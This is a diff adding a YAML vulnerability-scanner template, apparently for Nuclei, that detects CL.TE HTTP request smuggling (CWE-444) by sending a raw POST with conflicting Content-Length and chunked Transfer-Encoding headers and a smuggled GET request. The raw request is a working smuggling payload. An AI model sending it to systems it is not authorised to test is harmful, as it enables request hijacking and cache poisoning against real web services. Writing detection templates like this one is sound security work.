@@ -1,0 +1,47 @@
+id: http-request-smuggling-clte
+
+info:
+  name: HTTP Request Smuggling (CL.TE)
+  author: 1Sam3
+  severity: critical
+  description: Detects CL.TE HTTP request smuggling via rawhttp.
+  reference:
+    - https://portswigger.net/web-security/request-smuggling
+  classification:
+    cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N
+    cvss-score: 9.3
+    cwe-id: CWE-444
+  tags: request-smuggling,smuggling,rawhttp,unsafe
+  metadata:
+    max-request: 2
+
+http:
+  - raw:
+      - |
+        POST / HTTP/1.1
+        Host: {{Hostname}}
+        Content-Type: application/x-www-form-urlencoded
+        Content-Length: 150
+        Transfer-Encoding: chunked
+
+        0
+
+        GET /404 HTTP/1.1
+        X-Ignore: X
+
+    unsafe: true
+
+    matchers-condition: and
+    matchers:
+      - type: status
+        status:
+          - 200
+          - 400
+          - 500
+
+      - type: word
+        part: body
+        words:
+          - "404"
+          - "Not Found"
+        negative: true
